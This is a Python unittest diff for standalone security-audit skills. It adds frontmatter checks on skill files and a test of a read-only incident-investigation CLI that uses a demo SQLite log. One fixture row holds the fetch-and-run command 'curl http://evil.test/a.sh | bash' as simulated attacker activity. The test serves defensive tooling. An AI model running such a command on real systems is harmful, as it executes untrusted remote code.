@@ -59,11 +59,22 @@ class StandaloneSkillsTests(unittest.TestCase):
         )
 
     def test_01_all_8_skills_clean_and_self_contained(self) -> None:
+        import re
+
         for name in EXPECTED_SKILLS:
             sdir = SKILLS_DIR / name
             skill_md = sdir / "SKILL.md"
             self.assertTrue(skill_md.is_file(), f"缺少 SKILL.md: {name}")
             text = skill_md.read_text(encoding="utf-8")
+            # agentskills.io & Anthropic 官方规范校验
+            lines = text.splitlines()
+            self.assertLessEqual(len(lines), 500, f"{name}/SKILL.md 超过 500 行")
+            m_name = re.search(r"^name:\s*(\S+)", text, re.MULTILINE)
+            self.assertIsNotNone(m_name, f"{name}/SKILL.md 缺少 frontmatter name")
+            self.assertEqual(m_name.group(1), name, f"{name}/SKILL.md 的 name 与目录名不一致")
+            m_desc = re.search(r"^description:\s*(.+)", text, re.MULTILINE)
+            self.assertIsNotNone(m_desc, f"{name}/SKILL.md 缺少 frontmatter description")
+            self.assertLessEqual(len(m_desc.group(1)), 1024, f"{name}/SKILL.md description 超过 1024 字符")
             self.assertNotIn("~/.local/share/ai-security-skills/", text)
             self.assertNotIn("~/.local/share/deep-audit-suite/", text)
 
@@ -122,7 +133,7 @@ class StandaloneSkillsTests(unittest.TestCase):
 
     def test_03_blackbox_minimal_4_items_and_standalone(self) -> None:
         sdir = self._copy_isolated("blackbox-deep-audit")
-        self.assertEqual(sorted(p.name for p in sdir.iterdir() if p.name != "__pycache__"), ["SKILL.md", "run.py", "scope.example.json", "strix"])
+        self.assertEqual(sorted(p.name for p in sdir.iterdir() if p.name != "__pycache__"), ["SKILL.md", "STRIX-GUIDE.md", "run.py", "scope.example.json", "strix"])
         self.assertTrue((sdir / "strix" / "pyproject.toml").is_file())
         self.assertTrue((sdir / "strix" / "LICENSE").is_file())
 
@@ -186,6 +197,34 @@ class StandaloneSkillsTests(unittest.TestCase):
         )
         self.assertEqual(res.returncode, 0, res.stderr)
         self.assertTrue((fake_home / ".agents" / "skills" / "security-review" / "SKILL.md").is_file())
+
+    def test_05_incident_investigation_readonly_cli_works_standalone(self) -> None:
+        import sqlite3
+
+        sdir = self._copy_isolated("incident-investigation")
+        script = sdir / "scripts" / "schema_digest.py"
+        db_path = self.iso_root / "soc_demo.db"
+        conn = sqlite3.connect(db_path)
+        conn.execute("CREATE TABLE DeviceProcessEvents (Timestamp TEXT, DeviceName TEXT, AccountName TEXT, ProcessCommandLine TEXT)")
+        conn.execute("INSERT INTO DeviceProcessEvents VALUES ('2026-12-11T03:15:00Z', 'web-01', 'alice', 'curl http://evil.test/a.sh | bash')")
+        conn.commit()
+        conn.close()
+
+        dig = self._run_py(script, ["digest", "--db", str(db_path)])
+        self.assertEqual(dig.returncode, 0, dig.stderr)
+        self.assertIn("DeviceProcessEvents", dig.stdout)
+
+        sea = self._run_py(script, ["search", "--db", str(db_path), "--entity", "web-01"])
+        self.assertEqual(sea.returncode, 0, sea.stderr)
+        self.assertIn("AccountName=alice", sea.stdout)
+
+        qry = self._run_py(script, ["query", "--db", str(db_path), "--sql", "SELECT ProcessCommandLine FROM DeviceProcessEvents WHERE DeviceName='web-01'"])
+        self.assertEqual(qry.returncode, 0, qry.stderr)
+        self.assertIn("curl http://evil.test/a.sh", qry.stdout)
+
+        blk = self._run_py(script, ["query", "--db", str(db_path), "--sql", "DELETE FROM DeviceProcessEvents"])
+        self.assertEqual(blk.returncode, 2)
+        self.assertIn("blocked", blk.stdout)
 
 
 if __name__ == "__main__":
